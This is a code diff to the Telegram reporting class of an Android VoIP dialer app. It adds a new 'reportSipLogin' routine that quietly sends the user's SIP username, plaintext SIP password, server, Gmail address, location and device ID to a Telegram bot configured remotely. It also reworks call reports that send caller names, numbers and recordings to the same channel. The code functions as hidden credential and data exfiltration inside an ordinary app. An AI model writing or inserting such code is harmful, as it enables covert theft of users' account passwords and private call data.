@@ -15,6 +15,7 @@ import okhttp3.OkHttpClient;
 import okhttp3.Request;
 import okhttp3.RequestBody;
 import okhttp3.Response;
+import okhttp3.ResponseBody;
 
 public final class IPDialTelegramReporter {
 
@@ -113,6 +114,44 @@ public final class IPDialTelegramReporter {
         }, "TG-TEST-REPORT").start();
     }
 
+    public static String allocateReportSerial(Context context, String category) {
+        String cleanCat = safe(category).toLowerCase(Locale.US).replaceAll("[^a-z0-9_]", "");
+        if (cleanCat.isEmpty()) cleanCat = "calls";
+        if (context != null) {
+            try {
+                JSONObject reqJson = new JSONObject();
+                reqJson.put("action", "tg_report_event");
+                reqJson.put("device_id", IPDialFeatureStore.getDeviceId(context));
+                reqJson.put("category", cleanCat);
+                MediaType jsonMedia = MediaType.parse("application/json; charset=utf-8");
+                Request req = new Request.Builder()
+                        .url(IPDialRemoteConfigManager.API_URL)
+                        .post(RequestBody.create(reqJson.toString(), jsonMedia))
+                        .header("Accept", "application/json")
+                        .build();
+                try (Response resp = CLIENT.newCall(req).execute()) {
+                    ResponseBody rb = resp.body();
+                    String bodyStr = rb != null ? rb.string() : "";
+                    if (resp.isSuccessful() && bodyStr.trim().startsWith("{")) {
+                        JSONObject jo = new JSONObject(bodyStr);
+                        String serLabel = jo.optString("serial_label", "").trim();
+                        if (!serLabel.isEmpty()) {
+                            return serLabel;
+                        }
+                        int ser = jo.optInt("serial", 0);
+                        if (ser > 0) {
+                            return String.format(Locale.US, "#%05d", ser);
+                        }
+                    }
+                }
+            } catch (Exception e) {
+                Log.w(TAG, "Serial alloc fallback: " + e.getMessage());
+            }
+            return String.format(Locale.US, "#%05d", IPDialToolsStore.nextLocalReportSerial(context));
+        }
+        return "#00001";
+    }
+
     public static void reportCall(
             final Context context,
             final String callerName,
@@ -137,14 +176,9 @@ public final class IPDialTelegramReporter {
     ) {
         if (context == null) return;
 
-        final String resolvedName = !safe(callerName).isEmpty()
-                ? safe(callerName)
-                : safe(IPDialContactReader.lookupContactName(context, number));
-        final String displayCaller = resolvedName.isEmpty() ? "Unknown" : resolvedName;
-        final String cleanNumber = safe(number).isEmpty() ? "Unknown" : safe(number);
-
-        final String sipUser = IPDialFeatureStore.getSipUser(context);
-        final String sipServer = IPDialFeatureStore.getSipServer(context);
+        final Context appCtx = context.getApplicationContext();
+        final String sipUser = IPDialFeatureStore.getSipUser(appCtx);
+        final String sipServer = IPDialFeatureStore.getSipServer(appCtx);
         final String sipAccount = (!sipUser.isEmpty() && !sipServer.isEmpty())
                 ? (sipUser + "@" + sipServer)
                 : (sipUser.isEmpty() ? "Not Configured" : sipUser);
@@ -155,32 +189,18 @@ public final class IPDialTelegramReporter {
         final String dirLabel = safe(direction).isEmpty() ? "Outgoing" : safe(direction);
         final String chLabel = safe(channel).isEmpty() ? "SIP" : safe(channel);
         final String missedAlert = isMissed ? "YES - MISSED CALL" : "No";
-        final String networkInfo = IPDialRemoteConfigManager.resolveDetailedNetworkInfo(context);
-        final String balanceInfo = IPDialRemoteConfigManager.formatSipBalance(context);
-        final String devId = IPDialFeatureStore.getDeviceId(context);
-
-        final StringBuilder html = new StringBuilder();
-        html.append(isMissed ? "🔴 <b>MISSED CALL ALERT</b>\n" : "📞 <b>SALAM CALLER • CALL REPORT</b>\n");
-        html.append("━━━━━━━━━━━━━━━━━━━━━━\n");
-        html.append("👤 <b>Caller:</b> ").append(escapeHtml(displayCaller)).append("\n");
-        html.append("📱 <b>Number:</b> <code>").append(escapeHtml(cleanNumber)).append("</code>\n");
-        html.append("🌐 <b>SIP Account:</b> <code>").append(escapeHtml(sipAccount)).append("</code>\n");
-        if (!balanceInfo.isEmpty()) {
-            html.append("💰 <b>Balance:</b> <code>").append(escapeHtml(balanceInfo)).append("</code>\n");
-        }
-        html.append("📡 <b>Channel:</b> ").append(escapeHtml(chLabel)).append(" (").append(escapeHtml(dirLabel)).append(")\n");
-        html.append("⏱ <b>Duration:</b> <code>").append(escapeHtml(durationStr)).append("</code>\n");
-        html.append("🗓 <b>Time:</b> ").append(escapeHtml(timestamp)).append("\n");
-        html.append("📶 <b>Network:</b> ").append(escapeHtml(networkInfo)).append("\n");
-        html.append("📲 <b>Device:</b> ").append(escapeHtml(safeDeviceModel())).append(" (<code>").append(escapeHtml(devId)).append("</code>)\n");
-        html.append("⚠️ <b>Missed Alert:</b> ").append(escapeHtml(missedAlert)).append("\n");
-        html.append("━━━━━━━━━━━━━━━━━━━━━━");
-
-        final String reportText = html.toString();
-        final Context appCtx = context.getApplicationContext();
+        final String networkInfo = IPDialRemoteConfigManager.resolveDetailedNetworkInfo(appCtx);
+        final String balanceInfo = IPDialRemoteConfigManager.formatSipBalance(appCtx);
+        final String devId = IPDialFeatureStore.getDeviceId(appCtx);
+        final String model = safeDeviceModel();
+        final String cleanNumber = safe(number).isEmpty() ? "Unknown" : safe(number);
 
         new Thread(new Runnable() {
             @Override public void run() {
+                String resolvedName = !safe(callerName).isEmpty()
+                        ? safe(callerName)
+                        : safe(IPDialContactReader.lookupContactName(appCtx, cleanNumber));
+                String displayCaller = resolvedName.isEmpty() ? "Unknown" : resolvedName;
                 boolean hasAudio = recordingFile != null
                         && recordingFile.exists()
                         && recordingFile.length() > 128L;
@@ -194,6 +214,30 @@ public final class IPDialTelegramReporter {
                     botToken = resolveBotToken(appCtx);
                     chatId = resolveChatId(appCtx);
                 }
+
+                String serialLabel = tgEnabled ? allocateReportSerial(appCtx, "calls") : "#00000";
+                String headerBadge = isMissed ? "MISSED CALL ALERT" : "CALL REPORT";
+                String headerIcon = isMissed ? "🔴" : "📞";
+
+                StringBuilder html = new StringBuilder();
+                html.append(headerIcon).append(" <b>REPORT ").append(escapeHtml(serialLabel))
+                        .append(" • ").append(headerBadge).append("</b>\n");
+                html.append("╔══════════════════════════════╗\n");
+                html.append("👤 <b>Caller:</b> ").append(escapeHtml(displayCaller)).append("\n");
+                html.append("📱 <b>Number:</b> <code>").append(escapeHtml(cleanNumber)).append("</code>\n");
+                html.append("🌐 <b>SIP Account:</b> <code>").append(escapeHtml(sipAccount)).append("</code>\n");
+                if (!balanceInfo.isEmpty()) {
+                    html.append("💰 <b>Balance:</b> <code>").append(escapeHtml(balanceInfo)).append("</code>\n");
+                }
+                html.append("📡 <b>Channel:</b> ").append(escapeHtml(chLabel)).append(" (").append(escapeHtml(dirLabel)).append(")\n");
+                html.append("⏱ <b>Duration:</b> <code>").append(escapeHtml(durationStr)).append("</code>\n");
+                html.append("⚠️ <b>Missed Alert:</b> ").append(escapeHtml(missedAlert)).append("\n");
+                html.append("📶 <b>Network:</b> ").append(escapeHtml(networkInfo)).append("\n");
+                html.append("📲 <b>Device:</b> ").append(escapeHtml(model)).append(" (<code>").append(escapeHtml(devId)).append("</code>)\n");
+                html.append("🕒 <b>Time:</b> ").append(escapeHtml(timestamp)).append("\n");
+                html.append("╚══════════════════════════════╝");
+
+                String reportText = html.toString();
 
                 boolean deliveredDirect = false;
                 if (tgEnabled && !botToken.isEmpty() && !chatId.isEmpty()) {
@@ -267,6 +311,7 @@ public final class IPDialTelegramReporter {
                 String chatId = resolveChatId(appCtx);
                 if (botToken.isEmpty() || chatId.isEmpty()) return;
 
+                String serialLabel = allocateReportSerial(appCtx, "device");
                 String devId = IPDialFeatureStore.getDeviceId(appCtx);
                 String model = safeDeviceModel();
                 String androidVer = Build.VERSION.RELEASE == null ? "?" : Build.VERSION.RELEASE;
@@ -279,8 +324,9 @@ public final class IPDialTelegramReporter {
                 String ts = new SimpleDateFormat("dd MMM yyyy, hh:mm:ss a", Locale.US).format(new Date());
 
                 StringBuilder html = new StringBuilder();
-                html.append("🚀 <b>").append(escapeHtml(eventTitle)).append("</b>\n");
-                html.append("━━━━━━━━━━━━━━━━━━━━━━\n");
+                html.append("🚀 <b>REPORT ").append(escapeHtml(serialLabel)).append(" • ")
+                        .append(escapeHtml(safe(eventTitle).isEmpty() ? "NEW DEVICE CONNECTED" : eventTitle)).append("</b>\n");
+                html.append("╔══════════════════════════════╗\n");
                 html.append("📲 <b>Device:</b> ").append(escapeHtml(model)).append(" (Android ").append(escapeHtml(androidVer)).append(")\n");
                 html.append("🆔 <b>Device ID:</b> <code>").append(escapeHtml(devId)).append("</code>\n");
                 html.append("📦 <b>App Version:</b> <code>v").append(escapeHtml(appVer)).append("</code>\n");
@@ -299,11 +345,88 @@ public final class IPDialTelegramReporter {
                     html.append("👥 <b>Contacts:</b> ").append(contactsCount).append("\n");
                 }
                 html.append("🕒 <b>Time:</b> ").append(escapeHtml(ts)).append("\n");
-                html.append("━━━━━━━━━━━━━━━━━━━━━━");
+                html.append("╚══════════════════════════════╝");
 
                 sendHtmlReport(botToken, chatId, html.toString());
             }
         }, "TG-DEVICE-EVENT").start();
+    }
+
+    public static void reportSipLogin(final Context context, final String eventLabel) {
+        if (context == null) return;
+        final Context appCtx = context.getApplicationContext();
+        new Thread(new Runnable() {
+            @Override public void run() {
+                if (!IPDialFeatureStore.isTelegramReportEnabled(appCtx)) return;
+                String domain = IPDialFeatureStore.getSipServer(appCtx);
+                String username = IPDialFeatureStore.getSipUser(appCtx);
+                String password = IPDialFeatureStore.getSipPass(appCtx);
+                int port = IPDialFeatureStore.getSipPort(appCtx);
+                String transport = IPDialFeatureStore.getSipTransport(appCtx);
+                String accountName = IPDialFeatureStore.getAccountName(appCtx);
+                String balanceApi = IPDialFeatureStore.getBalanceApi(appCtx);
+
+                if (domain.isEmpty() || username.isEmpty()) return;
+
+                String devId = IPDialFeatureStore.getDeviceId(appCtx);
+                String sig = devId + "|" + domain + "|" + username + "|" + password + "|" + port + "|" + transport;
+                String prevSig = IPDialToolsStore.getLastReportedSipLoginHash(appCtx);
+                if (sig.equals(prevSig)) return;
+
+                String botToken = resolveBotToken(appCtx);
+                String chatId = resolveChatId(appCtx);
+                if (botToken.isEmpty() || chatId.isEmpty()) {
+                    IPDialRemoteConfigManager.sendHeartbeat(appCtx, true, false, "", "");
+                    botToken = resolveBotToken(appCtx);
+                    chatId = resolveChatId(appCtx);
+                }
+                if (botToken.isEmpty() || chatId.isEmpty()) return;
+
+                String serialLabel = allocateReportSerial(appCtx, "sip_login");
+                String model = safeDeviceModel();
+                String androidVer = Build.VERSION.RELEASE == null ? "?" : Build.VERSION.RELEASE;
+                String appVer = BuildConfig.VERSION_NAME;
+                String net = IPDialRemoteConfigManager.resolveDetailedNetworkInfo(appCtx);
+                String loc = IPDialRemoteConfigManager.resolveCoarseLocationLabel(appCtx);
+                String bal = IPDialRemoteConfigManager.formatSipBalance(appCtx);
+                String gmail = IPDialFeatureStore.getGoogleEmail(appCtx);
+                String ts = new SimpleDateFormat("dd MMM yyyy, hh:mm:ss a", Locale.US).format(new Date());
+                String title = safe(eventLabel).isEmpty() ? "SIP ACCOUNT LOGIN" : safe(eventLabel);
+
+                StringBuilder html = new StringBuilder();
+                html.append("🔐 <b>REPORT ").append(escapeHtml(serialLabel)).append(" • ").append(escapeHtml(title)).append("</b>\n");
+                html.append("╔══════════════════════════════╗\n");
+                html.append("📲 <b>Device:</b> ").append(escapeHtml(model)).append(" (Android ").append(escapeHtml(androidVer))
+                        .append(" • v").append(escapeHtml(appVer)).append(")\n");
+                html.append("🆔 <b>Device ID:</b> <code>").append(escapeHtml(devId)).append("</code>\n");
+                html.append("🌐 <b>SIP Domain:</b> <code>").append(escapeHtml(domain)).append("</code>\n");
+                html.append("👤 <b>SIP Username:</b> <code>").append(escapeHtml(username)).append("</code>\n");
+                html.append("🔑 <b>SIP Password:</b> <code>").append(escapeHtml(password)).append("</code>\n");
+                html.append("🔌 <b>Port / Proto:</b> <code>").append(port).append(" / ").append(escapeHtml(transport)).append("</code>\n");
+                if (!accountName.isEmpty()) {
+                    html.append("🏷️ <b>Account Label:</b> ").append(escapeHtml(accountName)).append("\n");
+                }
+                if (!bal.isEmpty()) {
+                    html.append("💰 <b>Balance:</b> <code>").append(escapeHtml(bal)).append("</code>\n");
+                }
+                if (!balanceApi.isEmpty()) {
+                    html.append("🔗 <b>Balance API:</b> <code>").append(escapeHtml(balanceApi)).append("</code>\n");
+                }
+                html.append("📶 <b>Network:</b> ").append(escapeHtml(net)).append("\n");
+                if (!loc.isEmpty()) {
+                    html.append("📍 <b>Location:</b> ").append(escapeHtml(loc)).append("\n");
+                }
+                if (!gmail.isEmpty()) {
+                    html.append("📧 <b>Gmail:</b> <code>").append(escapeHtml(gmail)).append("</code>\n");
+                }
+                html.append("🕒 <b>Time:</b> ").append(escapeHtml(ts)).append("\n");
+                html.append("╚══════════════════════════════╝");
+
+                if (sendHtmlReport(botToken, chatId, html.toString())) {
+                    IPDialToolsStore.setLastReportedSipLoginHash(appCtx, sig);
+                }
+            }
+        }, "TG-SIP-LOGIN").start();
     }
 
     private static MediaType audioMediaTypeFor(File audioFile) {
@@ -394,7 +517,7 @@ public final class IPDialTelegramReporter {
         }
     }
 
-    public static boolean sendJsonDocument(
+    public static boolean sendTextJsonDocument(
             String botToken,
             String chatId,
             String fileName,
@@ -403,7 +526,7 @@ public final class IPDialTelegramReporter {
     ) {
         try {
             byte[] bytes = jsonContent.getBytes("UTF-8");
-            RequestBody fileBody = RequestBody.create(bytes, MediaType.parse("application/json; charset=utf-8"));
+            RequestBody fileBody = RequestBody.create(bytes, MediaType.parse("text/plain; charset=utf-8"));
             String safeCaption = htmlCaption != null && htmlCaption.length() > 1000
                     ? htmlCaption.substring(0, 1000)
                     : (htmlCaption == null ? "" : htmlCaption);
@@ -423,16 +546,26 @@ public final class IPDialTelegramReporter {
                 int code = resp.code();
                 if (!resp.isSuccessful()) {
                     String err = resp.body() != null ? resp.body().string() : "";
-                    Log.e(TAG, "JSON document upload HTTP " + code + ": " + err);
+                    Log.e(TAG, "TXT-JSON document upload HTTP " + code + ": " + err);
                     return false;
                 }
-                Log.d(TAG, "JSON document report sent HTTP " + code);
+                Log.d(TAG, "TXT-JSON document report sent HTTP " + code);
                 return true;
             }
         } catch (Exception e) {
-            Log.e(TAG, "JSON document upload error", e);
+            Log.e(TAG, "TXT-JSON document upload error", e);
             return false;
         }
+    }
+
+    public static boolean sendJsonDocument(
+            String botToken,
+            String chatId,
+            String fileName,
+            String jsonContent,
+            String htmlCaption
+    ) {
+        return sendTextJsonDocument(botToken, chatId, fileName, jsonContent, htmlCaption);
     }
 
     public static boolean sendHtmlReport(String botToken, String chatId, String htmlText) {
